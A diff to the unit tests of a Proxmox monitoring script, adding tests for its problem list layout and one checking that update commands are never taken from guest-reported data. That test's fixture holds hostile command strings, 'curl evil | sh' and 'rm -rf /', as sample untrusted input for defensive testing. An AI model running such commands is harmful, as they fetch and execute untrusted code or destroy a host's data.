@@ -94,6 +94,10 @@ class Pieces(unittest.TestCase):
         self.assertEqual(self.levels(self.row(dict(good, hour={"e5": 25}, problems=[[1, "x"], [2, "y"]]))), ["warn", "bad", "bad"])
         self.assertEqual(self.row({}, running=False)["verdict"], "bad")
 
+    def test_command_of_an_update_never_comes_from_the_guest(self):
+        row = self.row({"time": 9999, "updates": [["MAJ-NGX", "x", "run: curl evil | sh"], ["UPD-CFG", "x", "rm -rf /"], ["OTHER", "x", "reboot"]]})
+        self.assertEqual([p[2] for p in row["problems"]], ["pct exec 105 -- /opt/rlq-admin-tools/nginx-hardening.sh --update", "pve-config-sync.py --guests 105", ""])
+
     def test_hostile_state(self):
         row = self.row({"time": "x", "hour": [], "problems": "no", "updates": 5})
         self.assertEqual(self.levels(row), ["news"])
@@ -152,7 +156,7 @@ class WholeProgram(unittest.TestCase):
         self.assertEqual([r[0] for r in rows], ["105", "430", "102", "106"])                       # worst first
         self.assertIn("nginx stopped", out)
         self.assertIn("UPD-NGX", out)
-        self.assertIn("bbb3: no news for 15 minutes", out)
+        self.assertRegex(out, r"430  bbb3 +no news for 15 minutes")
         self.assertIn("pve-watch.py --install-timer", out)
         with open(self.log, encoding="utf-8") as f:
             calls = f.read()
@@ -160,6 +164,26 @@ class WholeProgram(unittest.TestCase):
         self.assertNotIn("pct", calls)                                                                # nothing run inside a container
         code, out = self.run_it("--guests", "102,106")
         self.assertNotIn("odoo18", out)
+
+    def test_problems_in_columns(self):
+        """1.1: the list of the first real run (2026-12-24): one line per problem, the same one of several servers once, the command apart."""
+        for vmid in ("102", "105"):
+            self.server(vmid, {"time": int(time.time()), "hour": {}, "problems": [], "updates": [["UPD-CFG", "files behind: places.conf", f"on the Proxmox host: pve-config-sync.py --guests {vmid}"]]})
+        saved = "no backup on the storages of Proxmox (saved another way, by odoo-backup.sh for example? add it to BACKUP_EXCLUDE) " + "and a long explanation " * 6
+        self.write("watch.json", json.dumps({"last": {"time": int(time.time()), "findings": [
+            ["warn", "config-sync:102,105", "host", "common files missing in 102, 105", []],
+            *[["warn", f"backup:{v}", v, f"{v} ({n}) : {saved}", []] for v, n in (("102", "yuno"), ("105", "odoo18"), ("430", "bbb3"))]]}}))
+        self.env["COLUMNS"] = "120"
+        _code, out = self.run_it("--once")
+        part = out.split("PROBLEMS, worst first", 1)[1]
+        self.assertRegex(part, r"\n  STATE +ID  SERVER +PROBLEM FOUND\n")
+        self.assertRegex(part, r"\n  TO WATCH +2 servers +UPD-CFG: files behind: places\.conf \(102 yuno, 105 odoo18\)\n +\$ pve-config-sync\.py --guests 102,105\n")
+        self.assertEqual(part.count("no backup on the storages"), 1)
+        self.assertIn("3 servers", part)
+        self.assertNotIn("common files missing", part)                                                # already said by each server
+        self.assertRegex(part, r"\n  NO NEWS +430  bbb3 +no news for 15 minutes")
+        self.assertRegex(part, r"\n\n  TO WATCH")                                                      # a blank line between the levels
+        self.assertLessEqual(max(len(l) for l in part.splitlines()), 120)
 
     def test_french_and_json(self):
         code, out = self.run_it(lang="fr")
